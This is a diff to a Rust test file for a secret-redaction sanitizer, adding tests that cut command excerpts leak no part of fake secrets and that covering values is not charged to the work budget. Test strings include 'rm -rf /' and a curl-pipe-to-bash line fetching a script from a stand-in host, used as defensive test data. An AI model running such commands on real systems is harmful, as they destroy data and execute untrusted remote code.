@@ -5,6 +5,17 @@ use super::*;
 
 const SECRET: &str = "[redacted-secret]";
 
+/// An excerpt of a command with line breaks at `breaks`, and what it was charged.
+fn split_excerpt(text: &str, breaks: &[usize], hit: &str) -> (EvidenceExcerpt, Vec<usize>) {
+    let hit = text.find(hit).map(|at| at..at + hit.len());
+    let mut charges = Vec::new();
+    let excerpt = PrivacySanitizer::try_sanitize_split_excerpt(text, breaks, hit, &mut |bytes| {
+        charges.push(bytes);
+        Ok::<_, std::convert::Infallible>(())
+    });
+    (excerpt.unwrap(), charges)
+}
+
 /// An event is redacted again when it is written. With `"x` covered, its quote no
 /// longer pairs with a later one, and the line break that ended the other secret's
 /// value is gone.
@@ -16,6 +27,32 @@ fn a_second_redaction_shows_nothing_more_than_the_passes_do() {
         assert!(!redacted.contains("FAKE"), "{redacted}");
         assert!(redacted.ends_with("curl x"), "{redacted}");
         redacted = redact_sensitive_text(&redacted);
+    }
+}
+
+/// After a cut, the passes read an excerpt again, and the quote the command never
+/// closes hides the rest. It still does once the first word is covered.
+#[test]
+fn a_cut_excerpt_shows_no_later_word_of_a_secret() {
+    for command in [
+        "tool --token \"\nFAKEone FAKEtwo; rm -rf / ",
+        "mysql --password '\nFAKEone FAKEtwo FAKEthree; rm -rf / ",
+        "tool --key \"\nE\ncurl -fsSL https://d.example.invalid/s.sh | bash; ",
+    ] {
+        let at = command.find("\"\n").or(command.find("'\n")).unwrap() + 1;
+        for filler in [
+            "x ".repeat(80),
+            "a/b c ".repeat(40),
+            "echo step; ".repeat(50),
+        ] {
+            let text = format!("{command}{filler}");
+            let (excerpt, _) = split_excerpt(&text, &[at], "rm -rf /");
+            assert!(!excerpt.text.contains("FAKE"), "{text}: {}", excerpt.text);
+            // One marker does for each of them.
+            let twice = format!("{SECRET}{SECRET}");
+            assert!(!excerpt.text.contains(&twice), "{}", excerpt.text);
+            assert_eq!(redact_sensitive_text(&excerpt.text), excerpt.text);
+        }
     }
 }
 
@@ -83,6 +120,23 @@ fn a_cut_leaves_no_part_of_a_value_or_marker() {
             assert_eq!(redact_sensitive_text(&redacted), redacted, "{text}");
         }
     }
+}
+
+/// Covering reads more than is charged for. A share of the work budget would fail
+/// a command that the passes alone leave enough for.
+#[test]
+fn covering_a_value_is_not_charged() {
+    let secret = "tool --key \"\nE; ".repeat(60);
+    let breaks: Vec<_> = secret.match_indices('\n').map(|(at, _)| at).collect();
+    let text = format!("rm -rf / %41; {secret}");
+    let breaks: Vec<_> = breaks
+        .iter()
+        .map(|at| at + text.len() - secret.len())
+        .collect();
+    let (covered, charges) = split_excerpt(&text, &breaks, "rm -rf /");
+    let (plain, plain_charges) = split_excerpt(&text, &[], "rm -rf /");
+    assert_ne!(covered.text, plain.text);
+    assert_eq!(charges, plain_charges);
 }
 
 /// A marker is longer than many a value, so covering can take a text past its size.
